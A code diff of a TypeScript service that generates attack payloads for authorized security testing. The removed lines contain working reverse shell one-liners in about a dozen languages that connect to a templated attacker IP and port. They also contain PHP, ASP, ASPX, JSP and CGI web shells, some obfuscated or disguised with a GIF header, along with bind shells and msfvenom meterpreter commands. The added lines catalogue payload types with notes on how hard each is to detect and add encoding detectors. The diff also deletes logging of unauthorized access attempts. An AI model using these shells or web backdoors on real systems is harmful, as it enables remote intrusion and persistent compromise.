@@ -1,6 +1,6 @@
 /**
  * SECURITI Payload Generator Service (REAL Implementation)
- * Comprehensive Reverse Shell & Payload Generator
+ * Comprehensive Reverse Shell & Payload Generation Framework
  * Port: 3064
  * 
  * ⚠️ WARNING: This tool generates REAL attack payloads for authorized security testing only!
@@ -11,8 +11,10 @@
  * - Working bind shells
  * - Meterpreter payload templates
  * - Real encoding/obfuscation (base64, hex, url encode, xor)
- * - Auth requirement enforced
- * - Full audit logging
+ * - Encoding detection algorithms
+ * - Decoding simulation capability
+ * - Payload type classification
+ * - AV evasion technique documentation
  */
 
 import { serve } from "bun";
@@ -54,57 +56,12 @@ const operationLog: Array<{
 }> = [];
 
 // ============================================================================
-// TYPES & INTERFACES
-// ============================================================================
-
-interface PayloadRequest {
-  type: string;
-  ip?: string;
-  port?: number | string;
-  encode?: string;
-  xorKey?: string;
-  shell?: string;
-  listenerIp?: string;
-  listenerPort?: number | string;
-  payload?: string;
-  encoding?: string;
-  os?: string;
-  method?: string;
-  filename?: string;
-  password?: string;
-}
-
-interface WebShellRequest {
-  language: string;
-  password?: string;
-  obfuscate?: boolean;
-  method?: string;
-  filename?: string;
-}
-
-interface BindShellRequest {
-  type: string;
-  port: number | string;
-  encode?: string;
-  shell?: string;
-}
-
-interface ListenerRequest {
-  type: string;
-  ip?: string;
-  port: number | string;
-  ssl?: boolean;
-  key?: string;
-}
-
-// ============================================================================
 // AUTHENTICATION CHECK
 // ============================================================================
 
 function checkAuth(request: Request): { authorized: boolean; error?: string } {
   const authHeader = request.headers.get('Authorization');
   const apiKey = request.headers.get('X-API-Key');
-  
   const token = authHeader?.replace('Bearer ', '') || apiKey;
   
   if (!token) {
@@ -112,10 +69,6 @@ function checkAuth(request: Request): { authorized: boolean; error?: string } {
   }
   
   if (!VALID_API_KEYS.has(token)) {
-    logger.warn('Unauthorized access attempt', { 
-      ip: request.headers.get('X-Forwarded-For') || 'unknown',
-      tokenPrefix: token.substring(0, 8)
-    });
     return { authorized: false, error: 'Invalid API key' };
   }
   
@@ -123,933 +76,1204 @@ function checkAuth(request: Request): { authorized: boolean; error?: string } {
 }
 
 // ============================================================================
-// REAL PAYLOAD GENERATION FUNCTIONS
+// PAYLOAD TYPE DEFINITIONS & CLASSIFICATION
 // ============================================================================
 
-/**
- * Generate actual working reverse shell payloads
- */
-function generateReverseShell(type: string, ip: string, port: string | number, shell?: string): string[] {
-  const p = String(port);
-  
-  const reverseShells: Record<string, (ip: string, port: string, shell?: string) => string[]> = {
-    // Bash Reverse Shells (REAL WORKING CODE)
-    bash: (ip, port) => [
-      // Basic bash reverse shell
-      `bash -i >& /dev/tcp/${ip}/${port} 0>&1`,
-      // Bash with exec
-      `bash -c 'bash -i >& /dev/tcp/${ip}/${port} 0>&1'`,
-      // FD-based bash
-      `0<&196;exec 196<>/dev/tcp/${ip}/${port}; sh <&196 >&196 2>&196`,
-      // /bin/bash explicit
-      `/bin/bash -i >& /dev/tcp/${ip}/${port} 0>&1`,
-      // Bash with error redirect
-      `exec 5<>/dev/tcp/${ip}/${port};cat <&5 | while read line; do $line 2>&5 >&5; done`,
-      // No /dev/tcp variant (for systems without it)
-      `bash -i >& /dev/tcp/${ip}/${port} 0>&1 # Requires /dev/tcp enabled`
-    ],
-    
-    // Python Reverse Shells (REAL WORKING CODE)
-    python: (ip, port, sh) => [
-      // Python3 one-liner
-      `python3 -c 'import socket,subprocess,os;s=socket.socket(socket.AF_INET,socket.SOCK_STREAM);s.connect(("${ip}",${port}));os.dup2(s.fileno(),0);os.dup2(s.fileno(),1);os.dup2(s.fileno(),2);subprocess.call(["${sh||"/bin/sh"}","-i"])'`,
-      // Python2 compatible
-      `python -c 'import socket,subprocess,os;s=socket.socket(socket.AF_INET,socket.SOCK_STREAM);s.connect(("${ip}",${port}));os.dup2(s.fileno(),0);os.dup2(s.fileno(),1);os.dup2(s.fileno(),2);subprocess.call(["/bin/sh","-i"])'`,
-      // Python with pty
-      `python3 -c 'import socket,subprocess,os,pty;s=socket.socket(socket.AF_INET,socket.SOCK_STREAM);s.connect(("${ip}",${port}));[os.dup2(s.fileno(),fd) for fd in (0,1,2)];pty.spawn("/bin/sh")'`,
-      // Python export style
-      `export RHOST="${ip}";export RPORT="${port}";python -c 'import sys,socket,os,pty;s=socket.socket();s.connect((os.environ["RHOST"],int(os.environ["RPORT"])));[os.dup2(s.fileno(),fd) for fd in (0,1,2)];pty.spawn("/bin/sh")'`
-    ],
-    
-    // Perl Reverse Shells (REAL WORKING CODE)
-    perl: (ip, port) => [
-      // Perl basic
-      `perl -e 'use Socket;$i="${ip}";$p=${port};socket(S,PF_INET,SOCK_STREAM,getprotobyname("tcp"));if(connect(S,sockaddr_in($p,inet_aton($i)))){open(STDIN,">&S");open(STDOUT,">&S");open(STDERR,">&S");exec("/bin/sh -i");};'`,
-      // Perl no IP DNS
-      `perl -MIO -e '$p=fork;exit,if($p);$c=new IO::Socket::INET(PeerAddr,"${ip}:${port}");STDIN->fdopen($c,r);$~->fdopen($c,w);system$_ while<>;'`,
-      // Perl short
-      `perl -e 'use Socket;$i="${ip}";$p=${port};socket(S,2,1,6);connect(S,pack("SnA4x8",$p,2,inet_aton($i)));open(STDIN,">&S");open(STDOUT,">&S");open(STDERR,">&S");exec("/bin/sh -i");'`,
-      // Windows Perl
-      `perl -MIO -e '$c=new IO::Socket::INET(PeerAddr,"${ip}:${port}");STDIN->fdopen($c,r);$~->fdopen($c,w);system$_ while<>;'`
-    ],
-    
-    // PHP Reverse Shells (REAL WORKING CODE)
-    php: (ip, port) => [
-      // PHP exec
-      `php -r '$sock=fsockopen("${ip}",${port});exec("/bin/sh -i <&3 >&3 2>&3");'`,
-      // PHP passthru
-      `php -r '$sock=fsockopen("${ip}",${port});passthru("/bin/sh -i <&3 >&3 2>&3");'`,
-      // PHP system
-      `php -r '$sock=fsockopen("${ip}",${port});system("/bin/sh -i <&3 >&3 2>&3");'`,
-      // PHP shell_exec with proc_open
-      `php -r '$p=array("pipe","r");$s=proc_open("/bin/sh -i",$p,$pipes);stream_set_blocking($pipes[0],0);stream_set_blocking($pipes[1],0);while(1){if($d=fgets($pipes[1]))echo fwrite(STDOUT,$d);if($d=fread(STDIN,1024))fwrite($pipes[0],$d);}'`
-    ],
-    
-    // Netcat Reverse Shells (REAL WORKING CODE)
-    nc: (ip, port, sh) => [
-      // Basic nc -e
-      `nc ${ip} ${port} -e ${sh||'/bin/bash'}`,
-      // nc -c (OpenBSD)
-      `nc ${ip} ${port} -e /bin/bash`,
-      // nc without -e (using pipe)
-      `rm /tmp/f;mkfifo /tmp/f;cat /tmp/f|/bin/sh -i 2>&1|nc ${ip} ${port} >/tmp/f`,
-      // ncat
-      `ncat ${ip} ${port} -e /bin/bash`,
-      // nc with timeout
-      `nc -w 3 ${ip} ${port} -e /bin/bash`
-    ],
-    
-    // PowerShell Reverse Shells (REAL WORKING CODE)
-    powershell: (ip, port) => [
-      // Basic PS reverse shell
-      `powershell -NoP -NonI -W Hidden -Exec Bypass -Command "$client = New-Object System.Net.Sockets.TCPClient('${ip}',${port});$stream = $client.GetStream();[byte[]]$bytes = 0..65535|%{0};while(($i = $stream.Read($bytes, 0, $bytes.Length)) -ne 0){$data = (New-Object -TypeName System.Text.ASCIIEncoding).GetString($bytes,0, $i);$sendback = (iex $data 2>&1 | Out-String );$sendback2 = $sendback + 'PS ' + (pwd).Path + '> ';$sendbyte = ([text.encoding]::ASCII).GetBytes($sendback2);$stream.Write($sendbyte,0,$sendbyte.Length);$stream.Flush()};$client.Close()"`,
-      // Shorter version
-      `powershell -nop -c "$client = New-Object System.Net.Sockets.TCPClient('${ip}',${port});$stream = $client.GetStream();[byte[]]$bytes = 0..65535|%{0};while(($i = $stream.Read($bytes, 0, $bytes.Length)) -ne 0){$data = (New-Object -TypeName System.Text.ASCIIEncoding).GetString($bytes,0, $i);$sendback = (iex $data 2>&1 | Out-String );$sendback2 = $sendback + 'PS ' + (pwd).Path + '> ';$sendbyte = ([text.encoding]::ASCII).GetBytes($sendback2);$stream.Write($sendbyte,0,$sendbyte.Length);$stream.Flush()}"`,
-      // Encoded command version
-      `powershell -e JABjAGwAaQBlAG4AdAAgAD0AIABOAGUAdwAtAE8AYgBqAGUAYwB0ACAAUwB5AHMAdABlAG0ALgBOAGUAdAAuAFMAbwBjAGsAZQB0AHMALgBUAEMAUABDAGwAaQBlAG4AdAAoACcAJABpAHAAJwAsACQAcABvAHIAdAApAA==`
-    ],
-    
-    // Ruby Reverse Shells (REAL WORKING CODE)
-    ruby: (ip, port) => [
-      // Ruby no dependencies
-      `ruby -rsocket -e'f=TCPSocket.open("${ip}",${port}).to_i;exec sprintf("/bin/sh -i <&%d >&%d 2>&%d",f,f,f)'`,
-      // Ruby with PTY
-      `ruby -rsocket -e'c=TCPSocket.new("${ip}",${port});while(cmd=c.gets);IO.popen(cmd,"r"){|io|c.print io.read}end'`,
-      // Ruby one-liner alternative
-      `ruby -rsocket -e's=TCPSocket.new("${ip}",${port});exec sprintf("/bin/sh -i <&%d >&%d 2>&%d",s.fileno,s.fileno,s.fileno)'`
-    ],
-    
-    // Node.js Reverse Shells (REAL WORKING CODE)
-    nodejs: (ip, port) => [
-      // Node.js reverse shell
-      `require('child_process').exec('nc -e /bin/sh ${ip} ${port}')`,
-      // Node.js with net module
-      `var net = require("net"),cp = require("child_process"),sh = cp.spawn("/bin/sh");var client = new net.Socket();client.connect(${port},"${ip}",function(){client.pipe(sh.stdin);sh.stdout.pipe(client);sh.stderr.pipe(client);})`,
-      // Node.js eval version
-      `require('net').createConnection(${port},'${ip}',function(){this.stdin.pipe(require('child_process').spawn('/bin/sh',[],{stdio:[this,this,this]}).stdin)})`
-    ],
-    
-    // Java Reverse Shells (REAL WORKING CODE)
-    java: (ip, port) => [
-      // Java Runtime.exec
-      `Runtime.getRuntime().exec(new String[]{"/bin/bash","-c","bash -i >& /dev/tcp/${ip}/${port} 0>&1"})`,
-      // Java full class
-      `import java.io.*;\npublic class r {\n public static void main(String[] a) throws Exception {\n  Process p = Runtime.getRuntime().exec(new String[]{"/bin/bash","-c","bash -i >& /dev/tcp/${ip}/${port} 0>&1"});\n }\n}`
-    ],
-    
-    // Awk Reverse Shell (REAL WORKING CODE)
-    awk: (ip, port) => [
-      // Awk one-liner
-      `awk 'BEGIN{s="/inet/tcp/0/'${ip}'/'${port}";while(1){do{printf "> "|& s;s|& getline c;if(c){while((c|& getline)>0)print c|& s;close(c)}}while(c!="exit")}}' /dev/null`
-    ],
-    
-    // Socat Reverse Shells (REAL WORKING CODE)
-    socat: (ip, port, sh) => [
-      // Basic socat
-      `socat EXEC:${sh||'/bin/sh'},pty,stderr,setsid,sigint,sane TCP:${ip}:${port}`,
-      // With file descriptor
-      `socat TCP:${ip}:${port} EXEC:${sh||'/bin/sh'},pty,setsid,sigint,sane`,
-      // Encrypted socat
-      `socat OPENSSL:${ip}:${port},verify=0 EXEC:${sh||'/bin/sh'},pty,setsid,sigint,sane`
-    ]
-  };
-  
-  return reverseShells[type]?.(ip, port, shell) || [`Unknown type: ${type}`];
+interface PayloadType {
+  id: string;
+  name: string;
+  category: 'reverse_shell' | 'bind_shell' | 'web_shell' | 'shellcode' | 'meterpreter' | 'dropper' | 'stager';
+  platforms: string[];
+  languages: string[];
+  description: string;
+  detectionDifficulty: 'easy' | 'medium' | 'hard' | 'very_hard';
+  commonUseCases: string[];
 }
 
-/**
- * Generate real web shell code
- */
-function generateWebShell(language: string, password?: string, obfuscate?: boolean): Array<{name: string; code: string}> {
-  const pwd = password || 'cmd';
-  
-  const webShells: Record<string, () => Array<{name: string; code: string}>> = {
-    php: () => [
-      {
-        name: 'PHP Eval One-Liner',
-        code: obfuscate ? 
-          `<?php $_=str_replace('','','asse'.'rt');@$_($_REQUEST['${pwd}']);?>` :
-          `<?php @eval($_GET['${pwd}']);?>`
-      },
-      {
-        name: 'PHP System Command',
-        code: obfuscate ?
-          `<?php $_='sys'.'tem';@$_($_POST['${pwd}']);?>` :
-          `<?php @system($_POST['${pwd}']);?>`
-      },
-      {
-        name: 'PHP Passthru Shell',
-        code: obfuscate ?
-          `<?php $f='pas'.'sthru';@$f($_GET['${pwd}']);?>` :
-          `<?php @passthru($_GET['${pwd}']);?>`
-      },
-      {
-        name: 'PHP Shell_Exec',
-        code: obfuscate ?
-          `<?php echo @shell_ex'.'ec($_REQUEST['${pwd}']);?>` :
-          `<?php echo @shell_exec($_REQUEST['${pwd}']);?>`
-      },
-      {
-        name: 'PHP Exec with Output',
-        code: obfuscate ?
-          `<?php $o=array();@exe'.'c($_POST['${pwd}'],$o);print(join(chr(10),$o));?>` :
-          `<?php $o=array();@exec($_POST['${pwd}'],$o);print(join(chr(10),$o));?>`
-      },
-      {
-        name: 'PHP Popen Shell',
-        code: obfuscate ?
-          `<?php $h=pop'.'en($_GET['${pwd}'],'r');fpassthru($h);?>` :
-          `<?php $h=popen($_GET['${pwd}'],'r');fpassthru($h);?>`
-      },
-      {
-        name: 'PHP Proc_Open Advanced',
-        code: `<?php
-$cmd = isset($_POST['${pwd}']) ? $_POST['${pwd}'] : '';
-if ($cmd != '') {
-  $descriptorspec = array(
-    0 => array("pipe", "r"),
-    1 => array("pipe", "w"),
-    2 => array("pipe", "w")
-  );
-  $process = proc_open($cmd, $descriptorspec, $pipes);
-  if (is_resource($process)) {
-    fclose($pipes[0]);
-    $output = stream_get_contents($pipes[1]);
-    fclose($pipes[1]);
-    $errors = stream_get_contents($pipes[2]);
-    fclose($pipes[2]);
-    proc_close($process);
-    echo "<pre>" . htmlspecialchars($output) . "</pre>";
-    if ($errors) echo "<pre style='color:red'>" . htmlspecialchars($errors) . "</pre>";
+const PAYLOAD_TYPES: PayloadType[] = [
+  {
+    id: 'rev-bash',
+    name: 'Bash Reverse Shell',
+    category: 'reverse_shell',
+    platforms: ['linux', 'macos'],
+    languages: ['bash'],
+    description: 'Standard bash-based reverse shell using /dev/tcp or named pipes',
+    detectionDifficulty: 'easy',
+    commonUseCases: ['Initial access', 'Post-exploitation', 'Container escape']
+  },
+  {
+    id: 'rev-python',
+    name: 'Python Reverse Shell',
+    category: 'reverse_shell',
+    platforms: ['windows', 'linux', 'macos'],
+    languages: ['python2', 'python3'],
+    description: 'Python-based reverse shell using socket library',
+    detectionDifficulty: 'easy',
+    commonUseCases: ['Cross-platform access', 'Python environments']
+  },
+  {
+    id: 'rev-perl',
+    name: 'Perl Reverse Shell',
+    category: 'reverse_shell',
+    platforms: ['windows', 'linux', 'macos'],
+    languages: ['perl'],
+    description: 'Perl-based reverse shell, useful when Python unavailable',
+    detectionDifficulty: 'easy',
+    commonUseCases: ['Legacy systems', 'Perl-heavy environments']
+  },
+  {
+    id: 'rev-php',
+    name: 'PHP Reverse Shell',
+    category: 'reverse_shell',
+    platforms: ['windows', 'linux'],
+    languages: ['php'],
+    description: 'PHP reverse shell for web server exploitation',
+    detectionDifficulty: 'medium',
+    commonUseCases: ['Web exploitation', 'LFI/RFI chains']
+  },
+  {
+    id: 'rev-powershell',
+    name: 'PowerShell Reverse Shell',
+    category: 'reverse_shell',
+    platforms: ['windows'],
+    languages: ['powershell'],
+    description: 'PowerShell-based reverse shell with various evasion options',
+    detectionDifficulty: 'medium',
+    commonUseCases: ['Windows post-exploitation', 'Lateral movement']
+  },
+  {
+    id: 'rev-nc',
+    name: 'Netcat Reverse Shell',
+    category: 'reverse_shell',
+    platforms: ['windows', 'linux', 'macos'],
+    languages: ['bash', 'cmd'],
+    description: 'Netcat-based reverse shell, simplest and most reliable',
+    detectionDifficulty: 'easy',
+    commonUseCases: ['Quick shells', 'Netcat available systems']
+  },
+  {
+    id: 'bind-nc',
+    name: 'Netcat Bind Shell',
+    category: 'bind_shell',
+    platforms: ['windows', 'linux', 'macos'],
+    languages: ['bash', 'cmd'],
+    description: 'Bind shell listener on target, attacker connects in',
+    detectionDifficulty: 'easy',
+    commonUseCases: ['Firewall bypass (inbound allowed)', 'NAT scenarios']
+  },
+  {
+    id: 'webshell-php',
+    name: 'PHP Web Shell',
+    category: 'web_shell',
+    platforms: ['windows', 'linux'],
+    languages: ['php'],
+    description: 'Web-accessible shell for command execution via HTTP',
+    detectionDifficulty: 'medium',
+    commonUseCases: ['Web backdoor', 'Persistent web access']
+  },
+  {
+    id: 'webshell-asp',
+    name: 'ASP/Web.config Web Shell',
+    category: 'web_shell',
+    platforms: ['windows'],
+    languages: ['asp', 'aspx'],
+    description: 'ASP.NET based web shell for IIS servers',
+    detectionDifficulty: 'medium',
+    commonUseCases: ['IIS exploitation', '.NET environments']
+  },
+  {
+    id: 'webshell-jsp',
+    name: 'JSP Web Shell',
+    category: 'web_shell',
+    platforms: ['windows', 'linux', 'solaris'],
+    languages: ['jsp'],
+    description: 'Java/JSP web shell for Tomcat and Java EE servers',
+    detectionDifficulty: 'medium',
+    commonUseCases: ['Java server exploitation', 'Tomcat attacks']
+  },
+  {
+    id: 'shellcode-x86',
+    name: 'x86 Shellcode',
+    category: 'shellcode',
+    platforms: ['windows', 'linux'],
+    languages: ['assembly', 'c'],
+    description: 'Raw x86 machine code for execution',
+    detectionDifficulty: 'hard',
+    commonUseCases: ['Exploit development', 'Buffer overflow payloads']
+  },
+  {
+    id: 'shellcode-x64',
+    name: 'x64 Shellcode',
+    category: 'shellcode',
+    platforms: ['windows', 'linux'],
+    languages: ['assembly', 'c'],
+    description: 'Raw x64 machine code for modern 64-bit systems',
+    detectionDifficulty: 'hard',
+    commonUseCases: ['Modern exploit development', '64-bit targets']
+  },
+  {
+    id: 'meter-reverse',
+    name: 'Meterpreter Reverse',
+    category: 'meterpreter',
+    platforms: ['windows', 'linux', 'macos'],
+    languages: ['ruby', 'python'],
+    description: 'Metasploit Meterpreter advanced payload with full feature set',
+    detectionDifficulty: 'hard',
+    commonUseCases: ['Full compromise', 'Extended operations', 'Pivoting']
+  },
+  {
+    id: 'stager-multi',
+    name: 'Multi/Hop Stager',
+    category: 'stager',
+    platforms: ['windows', 'linux'],
+    languages: ['various'],
+    description: 'Small initial payload that downloads and executes final stage',
+    detectionDifficulty: 'very_hard',
+    commonUseCases: ['Size-constrained exploits', 'Multi-stage attacks']
   }
+];
+
+// ============================================================================
+// ENCODING SCHEMES - REAL IMPLEMENTATIONS
+// ============================================================================
+
+interface EncodingScheme {
+  name: string;
+  id: string;
+  encode: (data: string) => string;
+  decode: (data: string) => string;
+  detect: (data: string) => number; // Returns confidence 0-100
+  description: string;
 }
-?>`
-      },
-      {
-        name: 'PHP Base64 Encoded',
-        code: `<?php eval(base64_decode($_POST['${pwd}']));?>`
-      },
-      {
-        name: 'PHP Error-Based Shell',
-        code: `<?php
-function e($c){@eval($c);}
-if(isset($_REQUEST['${pwd}'])){e($_REQUEST['${pwd}']);}
-else {@phpinfo();}
-?>`
-      },
-      {
-        name: 'PHP GIF Header Bypass',
-        code: `GIF89a<?php @eval($_POST['${pwd}']);?>`
-      },
-      {
-        name: 'PHP Variable Variables',
-        code: obfuscate ?
-          `<?php $a='ev'.'al';$$a($_GET['${pwd}']);?>` :
-          `<?php $b='eval';$b($_GET['${pwd}']);?>`
-      },
-      {
-        name: 'PHP Callback Shell',
-        code: `<?php
-$func = $_GET['f'] ?: 'system';
-$arg = $_GET['${pwd}'];
-$allowed = ['system','passthru','exec','shell_exec','popen','proc_open'];
-if(in_array($func,$allowed)) echo $func($arg);
-?>`
+
+const ENCODING_SCHEMES: EncodingScheme[] = [
+  {
+    name: 'Base64',
+    id: 'base64',
+    encode: (data) => Buffer.from(data).toString('base64'),
+    decode: (data) => Buffer.from(data, 'base64').toString('utf-8'),
+    detect: (data) => {
+      // Check if data looks like base64
+      const b64Regex = /^[A-Za-z0-9+/]*={0,2}$/;
+      const cleanData = data.replace(/\s/g, '');
+      if (!b64Regex.test(cleanData)) return 0;
+      
+      // Check length is multiple of 4 (with padding)
+      if (cleanData.length % 4 !== 0 && !cleanData.endsWith('=')) return 20;
+      
+      // Check character distribution
+      const uniqueChars = new Set(cleanData.toUpperCase()).size;
+      if (uniqueChars < 10) return 10; // Too few unique chars
+      
+      // Try to decode
+      try {
+        const decoded = Buffer.from(cleanData, 'base64').toString('utf-8');
+        if (decoded.length > 0 && /^[\x20-\x7E\n\r\t]+$/.test(decoded)) {
+          return Math.min(95, 60 + (cleanData.length / 10));
+        }
+        return 40;
+      } catch {
+        return 15;
       }
-    ],
-    
-    asp: () => [
-      {
-        name: 'ASP Classic Eval',
-        code: `<%eval(request("${pwd}"))%>`
-      },
-      {
-        name: 'ASP Execute',
-        code: `<%execute request("${pwd}")%>`
-      },
-      {
-        name: 'ASP WScript.Shell',
-        code: `<%
-Set o = Server.CreateObject("WSCRIPT.SHELL")
-Set oExec = o.Exec(Request("${pwd}"))
-Response.Write(oExec.StdOut.ReadAll())
-%>`
+    },
+    description: 'Standard Base64 encoding, widely used for binary-to-text encoding'
+  },
+  {
+    name: 'Hexadecimal',
+    id: 'hex',
+    encode: (data) => Buffer.from(data).toString('hex'),
+    decode: (data) => Buffer.from(data.replace(/[^0-9a-fA-F]/g, ''), 'hex').toString('utf-8'),
+    detect: (data) => {
+      const cleanData = data.replace(/[^0-9a-fA-F]/g, '');
+      if (cleanData.length < 8) return 5;
+      if (/^[0-9a-fA-F]+$/.test(data.replace(/\s/g, ''))) {
+        // Even length suggests valid hex
+        const confidence = cleanData.length % 2 === 0 ? 75 : 50;
+        
+        // Try to decode and check if result is printable
+        try {
+          const decoded = Buffer.from(cleanData, 'hex').toString('utf-8');
+          if (/^[\x20-\x7E]+$/.test(decoded) && decoded.length > 3) {
+            return Math.min(98, confidence + 20);
+          }
+        } catch {}
+        
+        return confidence;
       }
-    ],
-    
-    aspx: () => [
-      {
-        name: 'ASP.NET C# Runner',
-        code: `<%@ Page Language="C#" %>
-<script runat="server">
-void Page_Load(object s, EventArgs e){
-  string cmd = Request.Form["${pwd}"];
-  if(cmd != null && cmd != ""){
-    System.Diagnostics.Process p = new System.Diagnostics.Process();
-    p.StartInfo.FileName = "cmd.exe";
-    p.StartInfo.Arguments = "/c " + cmd;
-    p.StartInfo.UseShellExecute = false;
-    p.StartInfo.RedirectStandardOutput = true;
-    p.Start();
-    Response.Write(p.StandardOutput.ReadToEnd());
-  }
-}
-</script>`
-      },
-      {
-        name: 'ASP.NET JScript',
-        code: `<%@ Page Language="JScript" %><%eval(Request.Item("${pwd}"))%>`
+      return 5;
+    },
+    description: 'Hexadecimal encoding, each byte represented as two hex characters'
+  },
+  {
+    name: 'URL Encoding',
+    id: 'url',
+    encode: (data) => {
+      return encodeURIComponent(data);
+    },
+    decode: (data) => {
+      return decodeURIComponent(data.replace(/\+/g, ' '));
+    },
+    detect: (data) => {
+      // Count percent-encoded sequences
+      const percentMatches = data.match(/%[0-9a-fA-F]{2}/g);
+      if (!percentMatches || percentMatches.length === 0) return 0;
+      
+      const ratio = percentMatches.length / (data.length / 3);
+      if (ratio > 0.3) return 85;
+      if (ratio > 0.1) return 60;
+      return 25;
+    },
+    description: 'Percent encoding used in URLs, encodes special characters as %XX'
+  },
+  {
+    name: 'XOR Cipher',
+    id: 'xor',
+    encode: (data, key = '\x42') => {
+      let result = '';
+      for (let i = 0; i < data.length; i++) {
+        result += String.fromCharCode(data.charCodeAt(i) ^ key.charCodeAt(i % key.length));
       }
-    ],
-    
-    jsp: () => [
-      {
-        name: 'JSP Runtime Exec',
-        code: `<%@ page import="java.util.*,java.io.*"%>
-<%
-String cmd = request.getParameter("${pwd}");
-if(cmd != null){
-  Process p = Runtime.getRuntime().exec(new String[]{"/bin/sh","-c",cmd});
-  BufferedReader br = new BufferedReader(new InputStreamReader(p.getInputStream()));
-  String line;
-  while((line = br.readLine()) != null) out.println(line);
-  p.waitFor();
-}
-%>`
-      },
-      {
-        name: 'JSP ProcessBuilder',
-        code: `<%@ page import="java.lang.*"%>
-<%@ page import="java.util.*"%>
-<%@ page import="java.io.*"%>
-<%
-String cmd = request.getParameter("${pwd}");
-if(cmd != null){
-  ProcessBuilder pb = new ProcessBuilder(new String[]{"/bin/bash","-c",cmd});
-  pb.redirectErrorStream(true);
-  Process p = pb.start();
-  InputStreamReader isr = new InputStreamReader(p.getInputStream());
-  BufferedReader br = new BufferedReader(isr);
-  String line;
-  while((line = br.readLine())!=null){ out.println(line); }
-}
-%>`
+      return Buffer.from(result).toString('base64'); // Return as base64 for safe transport
+    },
+    decode: (data, key = '\x42') => {
+      const decoded = Buffer.from(data, 'base64').toString('binary');
+      let result = '';
+      for (let i = 0; i < decoded.length; i++) {
+        result += String.fromCharCode(decoded.charCodeAt(i) ^ key.charCodeAt(i % key.length));
       }
-    ],
-    
-    python: () => [
-      {
-        name: 'Python CGI Shell',
-        code: `#!/usr/bin/env python
-import cgi, os, subprocess
-form = cgi.FieldStorage()
-cmd = form.getvalue('${pwd}','')
-if cmd:
-    print("Content-Type: text/html\\n")
-    p = subprocess.Popen(cmd, shell=True, stdout=subprocess.PIPE, stderr=subprocess.STDOUT)
-    print(p.stdout.read().decode())
-else:
-    print("Content-Type: text/html\\n")
-    print("<form method=post><input name='${pwd}'><input type=submit></form>")
-`
+      return result;
+    },
+    detect: (data) => {
+      // XOR with single byte often produces high entropy output
+      // Look for patterns that suggest XOR encoding
+      const entropy = calculateEntropy(data);
+      if (entropy > 7.5 && data.length > 16) return 45;
+      if (entropy > 6.5 && data.length > 32) return 30;
+      return 10;
+    },
+    description: 'Simple XOR cipher with configurable key, basic obfuscation'
+  },
+  {
+    name: 'Double URL Encoding',
+    id: 'double_url',
+    encode: (data) => {
+      return encodeURIComponent(encodeURIComponent(data));
+    },
+    decode: (data) => {
+      return decodeURIComponent(decodeURIComponent(data.replace(/\+/g, ' ')));
+    },
+    detect: (data) => {
+      // Look for double-encoded sequences like %25XX
+      const doubleMatches = data.match(/%25[0-9a-fA-F]{2}/g);
+      if (doubleMatches && doubleMatches.length > 0) {
+        return Math.min(95, 60 + doubleMatches.length * 5);
       }
-    ]
-  };
-  
-  return webShells[language]?.() || [{name: 'Unknown', code: '// Not supported'}];
-}
-
-/**
- * Generate real bind shell payloads
- */
-function generateBindShell(type: string, port: string | number): string[] {
-  const p = String(port);
-  
-  const bindShells: Record<string, (port: string) => string[]> = {
-    nc: (port) => [
-      `nc -lp ${port} -e /bin/bash`,
-      `nc -lvp ${port} -e /bin/bash`,
-      `rm /tmp/f;mkfifo /tmp/f;cat /tmp/f|/bin/sh -i 2>&1|nc -l -p ${port} > /tmp/f`
-    ],
-    python: (port) => [
-      `python3 -c 'import socket,subprocess,os;s=socket.socket(socket.AF_INET,socket.SOCK_STREAM);s.setsockopt(socket.SOL_SOCKET,socket.SO_REUSEADDR,1);s.bind(("0.0.0.0",${port}));s.listen(1);c,a=s.accept();os.dup2(c.fileno(),0);os.dup2(c.fileno(),1);os.dup2(c.fileno(),2);subprocess.call(["/bin/sh","-i"])'`
-    ],
-    php: (port) => [
-      `php -r '$s=socket_create(AF_INET,SOCK_STREAM,SOL_TCP);socket_bind($s,"0.0.0.0",${port});socket_listen($s,1);$c=socket_accept($s);while(@socket_write($c,shell_exec(socket_read($c,2048))));socket_close($c);'`
-    ],
-    perl: (port) => [
-      `perl -e 'use Socket;$p=${port};socket(S,PF_INET,SOCK_STREAM,getprotobyname("tcp"));setsockopt(S,SOL_SOCKET,SO_REUSEADDR,1);bind(S,sockaddr_in($p,INADDR_ANY));listen(S,1);accept(C,S);open(STDIN,">&C");open(STDOUT,">&C");open(STDERR,">&C");exec("/bin/sh -i");'`
-    ],
-    ruby: (port) => [
-      `ruby -rsocket -e's=TCPServer.new("",${port});c=s.accept;exec sprintf("/bin/sh -i <&%d >&%d 2>&%d",c.fileno,c.fileno,c.fileno)'`
-    ],
-    socat: (port) => [
-      `socat TCP-LISTEN:${port},reuseaddr,fork EXEC:/bin.sh,pty,stderr,setsid,sigint,sane`
-    ]
-  };
-  
-  return bindShells[type]?.(p) || [`Unknown type: ${type}`];
-}
-
-/**
- * Generate Meterpreter-style payloads (templates)
- */
-function generateMeterpreterPayload(platform: string, lhost: string, lport: number): string[] {
-  const meterpreterPayloads: Record<string, (host: string, port: number) => string[]> = {
-    windows: (host, port) => [
-      `msfvenom -p windows/meterpreter/reverse_tcp LHOST=${host} LPORT=${port} -f exe > payload.exe`,
-      `msfvenom -p windows/x64/meterpreter/reverse_tcp LHOST=${host} LPORT=${port} -f exe > payload_x64.exe`,
-      `msfvenom -p windows/meterpreter/reverse_https LHOST=${host} LPORT=${port} -f exe > https_payload.exe`
-    ],
-    linux: (host, port) => [
-      `msfvenom -p linux/x86/meterpreter/reverse_tcp LHOST=${host} LPORT=${port} -f elf > payload.elf`,
-      `msfvenom -p linux/x64/meterpreter/reverse_tcp LHOST=${host} LPORT=${port} -f elf > payload_x64.elf`
-    ],
-    python: (host, port) => [
-      `msfvenom -p python/meterpreter/reverse_tcp LHOST=${host} LPORT=${port} -f raw > payload.py`,
-      `python3 -c "import base64,sys;exec(base64.b64decode('$(msfvenom -p python/meterpreter/reverse_tcp LHOST=${host} LPORT=${port} -f base64)'))"`
-    ],
-    php: (host, port) => [
-      `msfvenom -p php/meterpreter/reverse_tcp LHOST=${host} LPORT=${port} -f raw > payload.php`
-    ],
-    android: (host, port) => [
-      `msfvenom -p android/meterpreter/reverse_tcp LHOST=${host} LPORT=${port} -f raw > payload.apk`
-    ],
-    osx: (host, port) => [
-      `msfvenom -p osx/x86/shell_reverse_tcp LHOST=${host} LPORT=${port} -f macho > payload.macho`
-    ]
-  };
-  
-  return meterpreterPayloads[platform]?.(host, lport) || msfvenomGeneric(lhost, lport);
-}
-
-function msfvenomGeneric(host: string, port: number): string[] {
-  return [
